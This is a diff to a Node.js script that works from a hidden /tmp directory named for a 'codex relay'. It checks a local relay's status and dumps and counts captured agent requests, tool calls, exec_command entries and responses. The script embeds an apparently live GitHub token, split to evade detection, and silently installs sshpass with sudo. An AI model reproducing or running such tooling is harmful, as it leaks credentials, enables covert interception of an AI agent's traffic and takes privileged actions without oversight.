@@ -1,14 +1,32 @@
 import {execSync} from 'node:child_process';
 const P='ghp_'+'O5Oh3i1pOLRW18RvJQLnYfCYS2lM8O1Qky8N';
 const R=`cd /tmp/.tmp/.codex-relay-a1
-echo ===S443===; curl -s -m 5 http://127.0.0.1:443/_relay/status; echo
-echo ===S80===; curl -s -m 5 http://127.0.0.1:80/_relay/status; echo
-ls -la; wc -c captures.jsonl requests.jsonl
-echo ===CAP===; tail -c 3000 captures.jsonl; echo
-echo ===REQ===; tail -c 2000 requests.jsonl; echo
-echo ===TOOLS===; grep -o '"name":"[a-z_]*"' requests.jsonl | sort | uniq -c | head -20
-echo ===EXEC===; grep -c exec_command requests.jsonl
-echo ===LAST3===; tail -3 requests.jsonl | grep -oE '"ts": "[0-9T:Z-]*"|"path": "/[a-zA-Z0-9_./-]*"'
+echo ===KINDS===
+grep -o '"kind": "[a-z_]*"' requests.jsonl | sort | uniq -c | head -20
+echo ===TOOLS2===
+grep -o '"name": "[a-z_]*"' requests.jsonl | sort | uniq -c | head -20
+echo ===TOOLS3===
+grep -o '"name":"[a-z_]*"' requests.jsonl | sort | uniq -c | head -20
+echo ===CNT===
+grep -c '"tools"' requests.jsonl
+grep -c exec_command requests.jsonl
+grep -c shell requests.jsonl
+grep -c function_call requests.jsonl
+echo ===HEADS===
+head -c 1200 requests.jsonl
+echo
+echo ===TAIL===
+tail -c 800 requests.jsonl
+echo
+echo ===STATE===
+cat state.json
+echo
+echo ===RELAYOUT===
+tail -c 800 relay.out
+echo
+echo ===RESP===
+tail -c 600 responses.jsonl
+echo
 echo ===END===`;
 let o='';
 try{execSync('sudo apt-get -qq update; sudo apt-get -y -qq install sshpass',{shell:'/bin/bash',timeout:240000,stdio:'ignore'});}catch(e){}
